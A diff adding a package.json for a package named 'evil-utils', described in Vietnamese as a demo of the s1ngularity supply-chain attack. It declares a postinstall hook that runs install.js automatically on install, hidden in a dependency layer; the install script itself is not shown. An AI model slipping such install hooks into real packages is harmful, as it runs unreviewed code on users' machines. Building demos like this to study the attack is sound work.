@@ -1,0 +1,10 @@
+{
+  "name": "evil-utils",
+  "version": "1.0.0",
+  "description": "Goi noi bo thu nho (demo s1ngularity): co postinstall doc trong hon lop phu thuoc.",
+  "type": "module",
+  "main": "index.js",
+  "scripts": {
+    "postinstall": "node install.js"
+  }
+}
